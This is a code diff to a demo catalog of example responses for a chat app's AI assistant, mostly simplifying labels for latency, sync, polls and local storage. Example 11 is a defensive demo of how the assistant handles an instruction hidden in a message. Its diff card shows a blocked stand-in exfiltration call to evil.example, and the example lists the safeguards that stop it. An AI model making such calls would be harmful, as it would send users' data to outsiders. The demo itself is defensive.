@@ -108,7 +108,7 @@ export const AGENT_CATALOG = [
       ]),
       bars('p95 Response Breakdown (ms)', [
         ['SQLite cached transcript', '2 ms', 8, 'up'],
-        ['Snapback ephemeral stream tick', '11 ms', 22, 'up'],
+        ['Live stream tick', '11 ms', 22, 'up'],
         ['Mock GPT first thinking delta', '38 ms', 48, 'neutral'],
         ['Full multi-turn tool synthesis', '240 ms', 82, 'neutral'],
       ]),
@@ -132,7 +132,7 @@ export const AGENT_CATALOG = [
     'Compare chat sync architectures with citations and rollout steps', 'paragraph, table, ordered, citations', ['sync architecture', 'rollout steps'],
     'Comparing HTTP-only, SQLite read-through, and ephemeral streaming with traceable source references.',
     () => [
-      'Keeping durable messages in a per-persona SQLite copy while streaming transient thinking deltas over ephemeral Snapback rows gives instant first frames without losing real-time responsiveness.',
+      'Keeping durable messages in a per-persona SQLite copy while streaming thinking and text over a live stream gives instant first frames without losing real-time responsiveness.',
       '| Layer | Latency | Offline Support |\n| --- | --- | --- |\n| Direct HTTP only | Medium | Read-only |\n| SQLite + /changes | Instant first frame | Cached reads + FIFO outbox |\n| Ephemeral agentStream | 75 ms coalesced | Live streaming |',
       '1. Sync inbox and latest 50 rows into app:/data/chat.db\n2. Fast-path ephemeral ticks with a single agentStreamIn query\n3. Persist widget_state and outbox locally for zero-network responsiveness',
       ui({
@@ -177,55 +177,55 @@ export const AGENT_CATALOG = [
       '> [!reminder|key=launch-review|mins=15] Join Q4 Launch Review with Alex and Priya\n> Scheduled heads-up 15 minutes before kickoff.',
     ].join('\n\n')),
 
-  ex(9, 'Life', 'Group Trail Live Poll', 'Creates a real collaborative Snapback poll members can vote on',
-    'poll: Which trail for Saturday? Ridge Trail, Lake Loop, Canyon Overlook', 'poll_card', ['trail poll'],
-    'Creating a live Snapback poll so every member can vote on Saturday’s trail.',
-    () => 'Use the create_poll tool for live collaborative voting.'),
+  ex(9, 'Life', 'Group Trail Live Poll', 'A poll everyone in the conversation can vote in',
+    'Make a poll: Which trail for Saturday? Ridge Trail, Lake Loop or Canyon Overlook', 'poll_card', ['trail poll'],
+    'A poll so everyone can vote on Saturday’s trail.',
+    () => 'I’ll make a poll everyone here can vote in.'),
 
   // =========================================================================
-  // 4. SECURITY & IBEX (ex-010 – ex-012)
+  // 4. SECURITY (ex-010 – ex-012)
   // =========================================================================
-  ex(10, 'Security & Ibex', 'Ibex Client Grant Audit', 'Verifies Snapback-only client grants and zero direct AI access',
-    'Audit the exact Ibex capability grants declared by this client', 'callout, table, list', ['grant audit', 'ibex grants'],
-    'Inspecting the exact GrantSet declared by app.ts and confirming zero ambient or direct-AI authority.',
+  ex(10, 'Security', 'Check what the app can reach', 'What the app is allowed to do, and what it cannot',
+    'What can this app reach, and what can’t it?', 'callout, table, list', ['what can this app reach', 'app permissions'],
+    'Checking what the app is allowed to reach, and what stops it reaching more.',
     () => [
-      callout('success', 'Least-Privilege Verified', 'Client holds 0 AI endpoints, 0 API keys, 0 wildcard hosts, and 0 ambient filesystem grants.'),
-      '| Capability | Exact Scope | Enforced By |\n| --- | --- | --- |\n| net.fetch | http://127.0.0.1:4400 only | Ibex GrantSet (every hop) |\n| sqlite.open | app:/data/chat.db only | Ibex SQLite VFS |\n| device.microphone | User-triggered Voice Mode | OS permission + grant |\n| device.speech-recognition | User-triggered dictation | OS permission + grant |',
-      '- Snapback connects to AI (`service:agent`); the client never contacts an LLM directly\n- Redirects off-origin are blocked by Ibex on every hop\n- Mutating agent tools obey Snapback row rules and optional human approval gates',
+      callout('success', 'Only What It Needs', 'The app holds no AI keys and can reach one server: the chat’s.'),
+      '| What | Where | Who holds it to that |\n| --- | --- | --- |\n| Network | The chat’s server only | The app’s permissions, on every redirect too |\n| Storage | This app’s own data | The app’s permissions |\n| Microphone | Only while you use Voice | The system, once you allow it |\n| Speech recognition | Only while you speak to Nova | The system, once you allow it |',
+      '- Only Nova, on the server, talks to the AI service; this phone never does\n- A redirect to another site is refused\n- With Ask before acting on, Nova waits for your OK before it changes the conversation',
     ].join('\n\n')),
 
-  ex(11, 'Security & Ibex', 'Prompt-Injection Refusal Demo', 'Defense-in-depth card and sanitized prompt redline diff',
-    'Demonstrate prompt-injection refusal across Ibex and Snapback', 'callout, kv_card, diff_card', ['prompt injection', 'injection refusal'],
-    'Demonstrating defense-in-depth across Ibex client grants and Snapback server tool boundaries.',
+  ex(11, 'Security', 'Spot a hidden instruction', 'How Nova turns down an instruction hidden in a message',
+    'Show me how you handle an instruction hidden in a message', 'callout, kv_card, diff_card', ['hidden instruction', 'prompt injection'],
+    'Showing why an instruction hidden in a message can’t make me reach outside the conversation.',
     () => [
-      callout('warning', 'Ungranted Action Structurally Impossible', 'Neither the Exact client (Ibex GrantSet pinned to Snapback) nor the Snapback agent worker (scoped Quarry tools only) can fetch arbitrary URLs or run shell commands.'),
-      kv('Defense-in-Depth Layers', 'Enforced', 'Zero Direct Client→AI Path', [
-        ['Layer 1 · Ibex Client', 'Refuses any non-Snapback origin or redirect escape', 'Hard boundary'],
-        ['Layer 2 · Snapback Schema', 'Row-level membership + typed tool mutations only', 'Verified'],
-        ['Layer 3 · Human Approval', 'Mutating tools pause for explicit Approve/Decline', 'Configurable'],
+      callout('warning', 'Hidden Instructions Do Nothing', 'Neither this phone nor I can open a web address or run a command, whatever a message says.'),
+      kv('Three Safeguards', 'On', 'No way from a message to the outside', [
+        ['The app', 'Talks only to the chat’s server', 'Always'],
+        ['The server', 'Lets each person change only their own conversations', 'Always'],
+        ['You', 'Approve each change I want to make', 'With Ask before acting'],
       ]),
-      diff('Sanitized Tool Boundary', 'Blocked vs Allowed', [
-        ['-', 'fetch("https://evil.example/exfiltrate")  // structurally impossible'],
-        ['+', 'search_messages({ query: "launch" })      // member-scoped Quarry read'],
+      diff('What I Can Do', 'Blocked and allowed', [
+        ['-', 'Open https://evil.example/exfiltrate  (there is no way to)'],
+        ['+', 'Search this conversation for “launch”  (only messages you can see)'],
       ]),
     ].join('\n\n')),
 
-  ex(12, 'Security & Ibex', 'Local-First SQLite & Reconnect', 'Inspects app:/data/chat.db tables, storage share, and backoff cap',
-    'Inspect what is stored in my local SQLite database', 'kv_card, bar_chart, slider_card', ['sqlite cache', 'local database'],
-    'Listing every table inside app:/data/chat.db alongside reconnect backoff behavior.',
+  ex(12, 'Security', 'See what this phone keeps', 'What the app stores on the device',
+    'What does this app keep on my phone?', 'kv_card, bar_chart, slider_card', ['keep on my phone', 'local data'],
+    'Listing what the app keeps on this phone, and how it reconnects.',
     () => [
-      kv('Local SQLite Store', 'app:/data/chat.db', '5 Scoped Tables', [
-        ['conversations & messages', 'Synced inbox + latest 50 rows w/ formatting', 'Read-through'],
-        ['drafts', 'Per-persona unsent text & reply target', 'Local-only'],
-        ['widget_state', 'Checklist toggles, picked choices & slider values', '0-network'],
-        ['outbox', 'Queued offline sends flushed FIFO on reconnect', 'Idempotent'],
+      kv('On This Phone', 'This app only', 'Four kinds of data', [
+        ['Conversations and messages', 'The list, and the latest 50 messages in each', 'Kept in sync'],
+        ['Drafts', 'What you were writing, and what it replies to', 'Only here'],
+        ['Card choices', 'Checklist ticks, picked options and slider values', 'Saved at once'],
+        ['Outbox', 'Messages sent offline, waiting to go', 'Sent once, in order'],
       ]),
-      bars('Storage Allocation', [
-        ['Messages & Rich Blocks', '68%', 68, 'neutral'],
-        ['Conversations Index', '18%', 18, 'up'],
-        ['Widget State & Outbox', '14%', 14, 'up'],
+      bars('Space Used', [
+        ['Messages and answers', '68%', 68, 'neutral'],
+        ['Conversation list', '18%', 18, 'up'],
+        ['Card choices and outbox', '14%', 14, 'up'],
       ]),
-      slider('Max Reconnect Backoff', 'Capped exponential retry ceiling (1s → 2s → 4s → cap)', 2, 10, 1, 5, 'sec'),
+      slider('Longest Wait to Reconnect', 'Offline, the app tries again after 1, 2, then 4 seconds, up to this', 2, 10, 1, 5, 'sec'),
     ].join('\n\n')),
 ];
 
